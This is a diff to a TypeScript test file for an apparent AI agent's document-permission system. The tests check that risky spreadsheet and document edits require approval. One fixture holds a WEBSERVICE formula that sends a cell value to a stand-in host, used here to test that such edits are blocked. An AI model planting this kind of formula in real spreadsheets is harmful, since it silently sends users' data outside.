@@ -1,6 +1,7 @@
 import assert from 'node:assert/strict';
 import { mkdirSync } from 'node:fs';
 import { type TestContext, test } from 'node:test';
+import type { JsonObject } from '@xinu/proto';
 import { PRESENT } from '../../src/access/rows.ts';
 import type { Called } from '../../src/tools/types.ts';
 import { oneSheet } from '../fixtures/workbooks/book.ts';
@@ -54,6 +55,16 @@ test('access.documents: a kept change of a document needs no yes with full acces
     });
 });
 
+test('access.documents: a new document that Undo could not take back asks with full access', async (t) => {
+  const x = await withAccess(t);
+  const { kept } = x.p.port('fileParts');
+  t.mock.method(kept, 'hasRoomFor', () => false);
+  const c = await alone(x, (w) => create(x, w, 'tea.xlsx'));
+  assert.equal(c.wait?.needs, 'approval', words(c));
+  assert.deepEqual(rules(x, c), ['full_access.asks.not_kept']);
+  assert.deepEqual(x.names(), []);
+});
+
 test('access.documents: after text from outside only a plain document goes on', async (t) => {
   const x = await withAccess(t);
   mkdirSync(x.path('rules'));
@@ -79,14 +90,52 @@ test('access.documents: one in a place that starts things asks each time, with f
     });
 });
 
-test('access.documents: a formula that hands the value to a service asks with full access, too', async (t) => {
-  const x = await withAccess(t);
+test('access.documents: a formula that hands the value to a service asks each time, in every mode', async (t) => {
   const rows = [['Price'], [4], [{ v: 1, f: '_xlfn.WEBSERVICE("https://a.example/?q="&A2)' }]];
-  x.put('papers/prices.xlsx', oneSheet(rows));
   const changes = [{ op: 'set', sheet: 'Data', cells: [{ ref: 'A2', value: { n: '5' } }] }];
-  const c = await alone(x, (w) => x.edit(w, x.path('prices.xlsx'), { changes }));
-  assert.equal(c.wait?.needs, 'approval', words(c));
-  assert.equal(x.edits().length, 0);
+  // A permission as wide as they come: also after text from outside, and where it could tell something.
+  const covers = { coversTainted: true, coversDisclosure: true };
+  for (const by of ['full access', 'permission', 'run_everything'])
+    await t.test(by, async (t) => {
+      const x = await withAccess(t, by === 'full access');
+      x.put('papers/sums.xlsx', oneSheet(rows));
+      x.put(`papers/${NOT_PLAIN}`, PRICES);
+      const subject = { kind: 'folder' as const, folderId: x.folderId };
+      if (by !== 'full access') x.p.grant({ ...{ tool: 'sheet', operation: 'edit', subject }, ...covers });
+      const mode = by === 'run_everything' ? by : 'ask';
+      const change = async (name: string, more?: JsonObject): Promise<Called> => {
+        const w = await x.p.atWork({ mode });
+        const c = await x.edit(w, x.path(name), more);
+        await w.end();
+        return c;
+      };
+      made(await change(NOT_PLAIN));
+      const c = await change('sums.xlsx', { changes });
+      isAsked(x, c, 'full_access.asks.sends');
+      const { rule, choices } = x.p.card(x.actionOf(c).id).body;
+      assert.match(rule, /hands values to a service/);
+      assert.deepEqual(choices, ['once', 'never', 'deny']);
+      assert.equal(x.edits().length, 1);
+    });
+});
+
+test('access.documents: a document in the workspace of its own run waits for no answer about a device', async (t) => {
+  const x = await editTools(t);
+  const strange = x.p.device('A Mac');
+  x.p.tx((tx) =>
+    tx.prepare("UPDATE devices SET let_in_by = 'dev_other' WHERE id = ?").run([strange.deviceId]),
+  );
+  const w = await x.p.atWork({ device: strange.deviceId });
+  const [name, markdown] = ['tea', 'Tea costs 4.'];
+  made(await x.call(w, 'files_write', { op: 'write', path: `${name}.md`, content: markdown }));
+  made(
+    await x.call(w, 'sheet', {
+      ...{ op: 'create', path: `${name}.xlsx`, kind: 'xlsx' },
+      sheets: [{ name: 'Data', columns: [{ name: 'Item', type: 'text' }], rows: [['Tea']] }],
+    }),
+  );
+  made(await x.call(w, 'doc', { op: 'create', path: `${name}.docx`, kind: 'docx', markdown }));
+  isAsked(x, await create(x, w, 'tea.xlsx'), 'device_cap');
 });
 
 test('access.documents: what a bot made out of text from outside stays that, and the owner’s own does not become it', async (t) => {
